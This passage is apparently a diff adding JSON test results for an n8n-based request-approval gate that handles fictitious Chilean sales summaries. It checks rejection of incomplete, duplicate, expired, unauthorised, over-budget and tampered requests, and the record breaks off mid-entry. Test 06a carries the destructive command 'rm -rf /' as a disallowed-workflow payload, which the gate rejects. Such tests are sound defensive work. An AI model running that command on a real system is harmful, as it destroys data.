@@ -1,0 +1,1516 @@
+[
+ {
+  "prueba": "01 Solicitud válida",
+  "esperado": "EJECUTADA",
+  "obtenido": "EJECUTADA",
+  "ok": true,
+  "ms": 528,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814A",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814A",
+   "estado": "EJECUTADA",
+   "decision": "EJECUTAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": {
+    "moneda": "CLP",
+    "lineas": [
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990,
+      "importe": 9990
+     },
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500,
+      "importe": 4500
+     }
+    ],
+    "unidades_totales": 4,
+    "neto": 14490,
+    "iva_pct": 19,
+    "iva": 2753,
+    "total": 17243,
+    "sku_mayor_importe": "B-002",
+    "huella": "fa6e7135",
+    "motor": "n8n Code node (sin IA)"
+   },
+   "errores": [],
+   "evidencias": {
+    "hash_solicitud": "ee9861268807a5e5585383ad774a24d749b4945ebc1ed00258a213485237e6d3",
+    "verificaciones": {
+     "formato": true,
+     "duplicado": true,
+     "autorizacion": true,
+     "gasto": true
+    },
+    "intento": 1,
+    "gate_execution_id": "2",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:15.109Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "02 Solicitud incompleta (sin objetivo ni criterios)",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 126,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814B",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814B",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Falta campo obligatorio: objetivo",
+    "Falta campo obligatorio: criterios_aceptacion"
+   ],
+   "evidencias": {
+    "hash_solicitud": "5df05f80a16921d9902d9f2f4ddb0eec6905637521b48c48a1dbfe60680a9aba",
+    "verificaciones": {
+     "formato": false,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "5",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:15.259Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "03 Solicitud duplicada (reenvío idéntico de 01)",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 100,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814A",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814A",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "DUPLICADA: ya registrada con estado COMPLETADA"
+   ],
+   "evidencias": {
+    "hash_solicitud": "ee9861268807a5e5585383ad774a24d749b4945ebc1ed00258a213485237e6d3",
+    "verificaciones": {
+     "formato": true,
+     "duplicado": false,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "7",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:15.358Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "04 Solicitud expirada",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 125,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814C",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-04T14:33:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814C",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Solicitud EXPIRADA"
+   ],
+   "evidencias": {
+    "hash_solicitud": "a03727b64d732453d9dc252547bc82205b6825a40b3ebf39b4decc3298992fdd",
+    "verificaciones": {
+     "formato": false,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "9",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:15.482Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "05a No autorizada: autorización inexistente",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 104,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814D",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-INVENTADA-99"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814D",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Autorización AUT-INVENTADA-99 no existe en el registro"
+   ],
+   "evidencias": {
+    "hash_solicitud": "eca11a0885fd9e99713a31291a1feb26734d59b6369a493a1041fc5c4a5fff49",
+    "verificaciones": {
+     "formato": true,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "11",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:15.591Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "05b No autorizada: aprobada por Marco (solo Miguel aprueba)",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 118,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814E",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-POR-MARCO"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814E",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Aprobador no habilitado"
+   ],
+   "evidencias": {
+    "hash_solicitud": "aed09f251cfc50f3b6f2246a0f0cbbba78ba243d05551939b90552c5157e1cb0",
+    "verificaciones": {
+     "formato": true,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": true
+    },
+    "intento": 1,
+    "gate_execution_id": "13",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:15.697Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "05c No autorizada: autorización suspendida",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 133,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814F",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-SUSPENDIDA"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814F",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Autorización en estado SUSPENDIDA"
+   ],
+   "evidencias": {
+    "hash_solicitud": "604354bb9668284fe0b56ab2606e29d568bfe438cf3197e705dfd0c2716e1e00",
+    "verificaciones": {
+     "formato": true,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": true
+    },
+    "intento": 1,
+    "gate_execution_id": "15",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:15.842Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "05d No autorizada: autorización vencida",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 107,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814G",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-VENCIDA"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814G",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Autorización vencida"
+   ],
+   "evidencias": {
+    "hash_solicitud": "61e2c74181ccac25104bd09aa7feb40fb0e5d8447a2a30ebe877d8c15d427d37",
+    "verificaciones": {
+     "formato": true,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": true
+    },
+    "intento": 1,
+    "gate_execution_id": "17",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:15.951Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "05e No autorizada: autorización de otro proyecto",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 102,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814H",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-OTRO-PROYECTO"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814H",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Autorización emitida para otro proyecto (CLIENTE-X)"
+   ],
+   "evidencias": {
+    "hash_solicitud": "1e7dd64f146dee875f1a589eac870c430e11e76903e1ed3500fbfbeb8ec651fc",
+    "verificaciones": {
+     "formato": true,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": true
+    },
+    "intento": 1,
+    "gate_execution_id": "19",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:16.054Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "05f No autorizada: autorización agotada",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 101,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814I",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-AGOTADA"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814I",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Autorización agotada (1/1 usos)"
+   ],
+   "evidencias": {
+    "hash_solicitud": "5c06e848cc21321904d6404a1946d666afea93a317f09009e561cea95e823d5e",
+    "verificaciones": {
+     "formato": true,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": true
+    },
+    "intento": 1,
+    "gate_execution_id": "21",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:16.154Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "06a Workflow no permitido (ejecutar_comando)",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 109,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814J",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "ejecutar_comando",
+   "parametros": {
+    "cmd": "rm -rf /"
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814J",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": null,
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Workflow no permitido: ejecutar_comando"
+   ],
+   "evidencias": {
+    "hash_solicitud": "1a90112ae769157b6318b26a02c4ab3daa70885698efb0582f5deedbcd9aa50e",
+    "verificaciones": {
+     "formato": false,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "23",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:16.260Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "06b Workflow no permitido (ID interno de n8n)",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 117,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814K",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "GROWTHIA-OP-RESUMEN-VENTAS",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814K",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": null,
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Workflow no permitido: GROWTHIA-OP-RESUMEN-VENTAS"
+   ],
+   "evidencias": {
+    "hash_solicitud": "25f540301378aba83749a3e79f1857aed59840d250d25aaf8924bf016bc68f5a",
+    "verificaciones": {
+     "formato": false,
+     "duplicado": true,
+     "autorizacion": false,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "25",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:16.382Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "07a Gasto no autorizado (1.000 CLP con tope 0)",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 118,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814L",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 1000,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814L",
+   "estado": "RECHAZADA",
+   "decision": "RECHAZAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": null,
+   "errores": [
+    "Gasto no autorizado: 1000 CLP (máximo 0 CLP)"
+   ],
+   "evidencias": {
+    "hash_solicitud": "a8334228186666a4080cd06204446147a50fadd985e74df502ce7d29fdfee919",
+    "verificaciones": {
+     "formato": true,
+     "duplicado": true,
+     "autorizacion": true,
+     "gasto": false
+    },
+    "intento": 1,
+    "gate_execution_id": "27",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:16.499Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "07b Gasto dentro del tope autorizado (3.000 de 5.000 CLP)",
+  "esperado": "EJECUTADA",
+  "obtenido": "EJECUTADA",
+  "ok": true,
+  "ms": 176,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814M",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-GASTO-5000"
+   },
+   "costos": {
+    "monto_estimado": 3000,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
+   "estado": "PENDIENTE"
+  },
+  "respuesta": {
+   "id_solicitud": "GRW-20261204-143814M",
+   "estado": "EJECUTADA",
+   "decision": "EJECUTAR",
+   "workflow": "resumen_ventas",
+   "proyecto": "DEMO-PRUEBAS",
+   "resultado": {
+    "moneda": "CLP",
+    "lineas": [
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990,
+      "importe": 9990
+     },
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1500,
+      "importe": 4500
+     }
+    ],
+    "unidades_totales": 4,
+    "neto": 14490,
+    "iva_pct": 19,
+    "iva": 2753,
+    "total": 17243,
+    "sku_mayor_importe": "B-002",
+    "huella": "fa6e7135",
+    "motor": "n8n Code node (sin IA)"
+   },
+   "errores": [],
+   "evidencias": {
+    "hash_solicitud": "023b5f54927743e7cc73ee5346698f8566f40744fc69ef89365b58d1d2bb98b0",
+    "verificaciones": {
+     "formato": true,
+     "duplicado": true,
+     "autorizacion": true,
+     "gasto": true
+    },
+    "intento": 1,
+    "gate_execution_id": "29",
+    "canal": "prueba_local",
+    "archivo_id": null
+   },
+   "fecha_ejecucion": "2026-12-04T14:38:16.671Z",
+   "costos": {
+    "ia": 0,
+    "nota": "Sin llamadas a modelos de IA; costo de infraestructura no medible por ejecución"
+   }
+  }
+ },
+ {
+  "prueba": "08a Alteración: mismo id_solicitud de 01 con precios cambiados",
+  "esperado": "RECHAZADA",
+  "obtenido": "RECHAZADA",
+  "ok": true,
+  "ms": 96,
+  "solicitud": {
+   "protocolo": "GROWTHIA-ORQ/1",
+   "id_solicitud": "GRW-20261204-143814A",
+   "proyecto": "DEMO-PRUEBAS",
+   "fecha_creacion": "2026-12-04T14:37:14Z",
+   "objetivo": "Resumen de ventas ficticias para validar el orquestador",
+   "workflow": "resumen_ventas",
+   "parametros": {
+    "moneda": "CLP",
+    "iva_pct": 19,
+    "items": [
+     {
+      "sku": "A-001",
+      "cantidad": 3,
+      "precio_unitario": 1
+     },
+     {
+      "sku": "B-002",
+      "cantidad": 1,
+      "precio_unitario": 9990
+     }
+    ]
+   },
+   "alcance": "datos_ficticios",
+   "criterios_aceptacion": [
+    "Total calculado con IVA 19%",
+    "Resultado registrado"
+   ],
+   "autorizacion": {
+    "auth_id": "AUT-DEMO-PRUEBAS-01"
+   },
+   "costos": {
+    "monto_estimado": 0,
+    "moneda": "CLP"
+   },
+   "expira": "2026-12-05T02:38:14Z",
